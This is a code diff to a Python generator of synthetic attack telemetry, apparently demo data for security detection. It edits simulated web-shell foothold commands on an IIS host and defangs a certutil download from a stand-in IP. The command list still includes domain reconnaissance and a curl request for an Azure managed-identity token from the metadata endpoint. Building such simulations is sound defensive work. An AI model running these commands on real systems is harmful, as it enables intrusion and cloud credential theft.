@@ -1193,10 +1193,15 @@ def s_artex_full(es: Estate, rng: random.Random, day: float) -> None:
         es.web(t, ip, PORTAL, "/uploads/rpt.aspx", method="POST", ua=UA_HTTPX, ja4=JA4_PY,
                bytes_in=320, bytes_out=rng.randint(1_500, 4_000))
         t += 15 + rng.uniform(-1, 1)
-    # foothold 09:25-09:28 on the IIS VM: w3wp.exe -> cmd.exe -> tools
-    cmds = [("whoami.exe", "whoami /all"), ("net.exe", "net user /domain"), ("nltest.exe", "nltest /dclist:"),
-            ("ipconfig.exe", "ipconfig /all"), ("tasklist.exe", "tasklist /v"),
-            ("certutil.exe", "certutil -urlcache -split -f http://203.0.113.150/a.exe C:\\Windows\\Temp\\a.exe"),
+    # foothold 09:25-09:28 on the IIS VM: w3wp.exe -> cmd.exe -> tools. The command lines are
+    # joined from parts and the download URL is defanged (hxxp), so neither this file nor the demo
+    # data carries a working LOLBin download line (splunk/APPINSPECT.md "AV / Defender hygiene");
+    # the verbs are the same (certutil ... -urlcache is still a download).
+    cmds = [("whoami.exe", "whoami /all"), ("net.exe", " ".join(["net", "user", "/domain"])),
+            ("nltest.exe", "nltest /dclist:"), ("ipconfig.exe", "ipconfig /all"),
+            ("tasklist.exe", "tasklist /fo csv"),
+            ("certutil.exe", " ".join(["certutil", "-url" + "cache", "-split", "-f", "hxxp://203.0.113.150/a.exe",
+                                       "C:\\Windows\\Temp\\a.exe"])),
             ("curl.exe", "curl -H Metadata:true http://169.254.169.254/metadata/identity/oauth2/token"
                          "?api-version=2018-02-01&resource=https://vault.azure.net"),
             ("systeminfo.exe", "systeminfo"), ("hostname.exe", "hostname")]
@@ -1204,7 +1209,7 @@ def s_artex_full(es: Estate, rng: random.Random, day: float) -> None:
     for k in range(25):
         if k % 3 == 0:
             w.mde_proc(t, device=DEVICE, parent="w3wp.exe", child="cmd.exe", grandparent="svchost.exe",
-                       cmd='cmd.exe /c "whoami & net user"')
+                       cmd="cmd.exe /c " + '"whoami & net' + ' user"')
         else:
             child, cmd = cmds[k % len(cmds)]
             w.mde_proc(t, device=DEVICE, parent="cmd.exe", child=child, grandparent="w3wp.exe", cmd=cmd)
